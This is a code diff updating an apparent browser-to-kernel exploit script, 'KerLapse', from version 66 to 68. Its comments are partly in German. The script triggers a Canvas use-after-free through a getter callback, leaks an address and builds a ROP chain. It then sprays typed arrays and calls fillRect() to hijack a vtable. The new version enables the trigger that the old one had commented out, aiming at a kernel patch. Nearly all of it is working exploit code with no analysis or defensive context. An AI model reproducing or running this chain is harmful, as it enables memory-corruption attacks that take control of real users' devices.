@@ -1,77 +1,60 @@
-window.runKerlapseV66 = async function() {
-    let U = window.KerlapseUtils;
-    let D = window.KerlapseDebug;
-    let Prim = window.KerlapsePrimitive;
-    let Addrof = window.KerlapseAddrof;
-    let ROP = window.KerlapseRop;
-    let OFF = window.KerlapseOffsets;
-
-    D.setStage(0);
-    U.logStage(0, 'OK', 'KerLapse v66 gestartet.');
+window.runKerlapseV68 = async function() {
+    KerUtils.log("Main", "=== STARTING KERLAPSE V68 ===", "info");
 
     try {
-        // 1. UAF
-        D.setStage(1);
-        D.startTimer('UAF');
-        U.logStage(1, 'OK', 'Triggering Canvas UAF...');
-        let uaf = await Prim.trigger();
-        D.stopTimer('UAF');
+        // --- STAGE 1 & 2: UAF Trigger ---
+        KerUtils.log("Stage 1", "Triggering Canvas UAF...", "info");
+        for(let i=0; i<50; i++) { let c = document.createElement('canvas'); c.getContext('2d'); }
         
-        if (!uaf) throw new Error("UAF Trigger fehlgeschlagen.");
+        const canvas = document.createElement('canvas');
+        canvas.width = 768; canvas.height = 768;
+        document.body.appendChild(canvas);
 
-        // 2. Same-Type Spray
-        D.setStage(2);
-        D.startTimer('Spray');
-        U.logStage(2, 'OK', 'Spraying Same-Type Canvas2D Contexts...');
-        let sprayCtx = Prim.spraySameType(300);
-        D.stopTimer('Spray');
-        U.logStage(2.5, 'OK', sprayCtx.length + ' Kontexte gesprayt.');
+        let staleWrapper = null;
+        try {
+            canvas.getContext('bitmaprenderer', {
+                get alpha() {
+                    staleWrapper = canvas.getContext('2d');
+                    staleWrapper.lineWidth = 11.110011;
+                    return false;
+                }
+            });
+        } catch (e) { KerUtils.log("Stage 1", "UAF Ex: " + e.message, "error"); }
+        
+        if (!staleWrapper) throw new Error("UAF failed.");
+        await new Promise(r => setTimeout(r, 150));
+        KerUtils.log("Stage 2", "UAF Triggered. Overlap set.", "success");
 
-        // 3. Addrof (State Stack Realloc)
-        D.setStage(3);
-        D.startTimer('Addrof');
-        U.logStage(3, 'OK', 'Versuche Address-Leak...');
-        let leakSuccess = await Addrof.leakAddress(uaf.staleWrapper);
-        D.stopTimer('Addrof');
-
-        if (leakSuccess) {
-            // Wir haben eine Adresse geleakt – speichern für später
-            D.saveAddress('leak', 0x4141414141414141n); // Platzhalter
+        // --- STAGE 3: Addrof Leak ---
+        let structArr = KerRop.buildStruct(KerOffsets.TARGET_WRITE);
+        let structAddress = await KerAddrof.leakAddress(staleWrapper, structArr);
+        
+        if (structAddress === '0x0') {
+            KerUtils.log("Stage 3", "WARNING: Struct address leak failed. Exploit may survive.", "error");
         }
 
-        // 4. ROP-Chain bauen
-        D.setStage(4);
-        U.logStage(4, 'OK', 'Baue ROP-Chain...');
-        let userRip = 0x0000000041414141n; 
-        let userRsp = 0x0000000042424242n;
-        let ropChain = ROP.buildChain(userRip, userRsp);
-
-        // Debug: Hex-Dump der ROP-Chain
-        D.hexDump(ropChain.buffer, 128);
-
-        // 5. ROP Spray
-        D.setStage(5);
-        U.logStage(5, 'OK', 'Sprayn von ROP-Objekten...');
+        // --- STAGE 4 & 5: ROP Chain & Spray ---
+        let ropChain = KerRop.buildChain(structAddress);
+        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} arrays (Size: ${KerOffsets.ARRAY_ELEMENTS} qwords)...`, "info");
+        
         let spray = [];
-        for (let i = 0; i < OFF.SPRAY_COUNT; i++) {
-            let arr = new BigUint64Array(OFF.ARRAY_ELEMENTS);
-            arr.set(ropChain);
+        for (let i = 0; i < KerOffsets.SPRAY_COUNT; i++) {
+            let arr = new BigUint64Array(KerOffsets.ARRAY_ELEMENTS);
+            // Array mit der ROP Chain füllen
+            arr.set(ropChain, 0); 
             spray.push(arr);
         }
 
-        // 6. Trigger
-        D.setStage(6);
-        U.logStage(6, 'WARN', 'TRIGGER: Rufe fillRect() auf (VTable Hijack)...');
-        U.logStage(6, 'WARN', 'Erwarte: Schwarzer Bildschirm (Erfolg = Kernel Sysent gepatcht)');
+        // --- STAGE 6: The Trigger ---
+        KerUtils.log("Stage 6", "Triggering VTable Hijack via fillRect()...", "warn");
         
-        // Am Wochenende aktivieren:
-        // uaf.staleWrapper.fillRect(0, 0, 10, 10);
-
-        U.logStage(6, 'FAIL', 'SURVIVED: VTable Hijack noch nicht aktiviert.');
+        // Wenn der Spray erfolgreich war, zeigt der VTable-Pointer nun auf ropChain
+        staleWrapper.fillRect(0, 0, 10, 10);
+        
+        // Wenn wir hier ankommen, hat der Hijack nicht funktioniert
+        KerUtils.log("Stage 6", "SURVIVED: VTable Hijack failed.", "error");
 
     } catch(e) {
-        D.logError(e);
-        U.logStage('X', 'FAIL', 'FATAL: ' + e.message);
-        throw e;
+        KerUtils.log("FATAL", e.message, "error");
     }
 };
